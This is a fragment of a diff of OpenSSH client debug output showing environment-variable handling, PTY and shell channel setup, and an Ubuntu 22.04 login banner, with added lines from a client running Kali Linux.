-debug1: channel 0: setting env LANG = "en_US.UTF-8"
-debug2: channel 0: request env confirm 0
-debug3: send packet: type 98
-debug3: Ignored env XDG_CURRENT_DESKTOP
-debug3: Ignored env SWAYSOCK
-debug3: Ignored env WAYLAND_DISPLAY
-debug3: Ignored env XDG_SESSION_CLASS
-debug3: Ignored env USER
-debug3: Ignored env DISPLAY
-debug3: Ignored env SHLVL
-debug3: Ignored env XDG_VTNR
-debug3: Ignored env XDG_SESSION_ID
-debug3: Ignored env XDG_RUNTIME_DIR
-debug3: Ignored env PATH
-debug3: Ignored env GDMSESSION
-debug3: Ignored env XDG_SESSION_EXTRA_DEVICE_ACCESS
-debug3: Ignored env DBUS_SESSION_BUS_ADDRESS
-debug3: Ignored env TERM
-debug1: channel 0: setting env COLORTERM = "truecolor"
-debug2: channel 0: request env confirm 0
-debug3: send packet: type 98
-debug3: Ignored env OLDPWD
-debug3: Ignored env LS_COLORS
-debug3: Ignored env LESS_TERMCAP_mb
-debug3: Ignored env LESS_TERMCAP_md
-debug3: Ignored env LESS_TERMCAP_me
-debug3: Ignored env LESS_TERMCAP_so
-debug3: Ignored env LESS_TERMCAP_se
-debug3: Ignored env LESS_TERMCAP_us
-debug3: Ignored env LESS_TERMCAP_ue
-debug3: Ignored env MANROFFOPT
-debug3: Ignored env EDITOR
-debug3: Ignored env VISUAL
-debug3: Ignored env INPUTRC
-debug3: Ignored env _
-debug2: channel 0: request shell confirm 1
-debug3: send packet: type 98
-debug2: channel_set_xtype: labeled channel 0 as session:shell (inactive timeout 0)
-debug3: client_repledge: enter
-debug1: pledge: fork
-debug2: channel_input_open_confirmation: channel 0: callback done
-debug2: channel 0: open confirm rwindow 0 rmax 32768
-debug3: receive packet: type 99
-debug2: channel_input_status_confirm: type 99 id 0
-debug2: PTY allocation request accepted on channel 0
-debug2: channel 0: rcvd adjust 2097152
-debug3: receive packet: type 99
-debug2: channel_input_status_confirm: type 99 id 0
-debug2: shell request accepted on channel 0
+debug3: Running on Linux 6.19.14+kali-amd64 #1 SMP PREEMPT_DYNAMIC Kali 6.19.14-1+kali1 ...
+...
 Welcome to Ubuntu 22.04.5 LTS (GNU/Linux 5.15.0-138-generic x86_64)
 
  * Documentation:  https://help.ubuntu.com
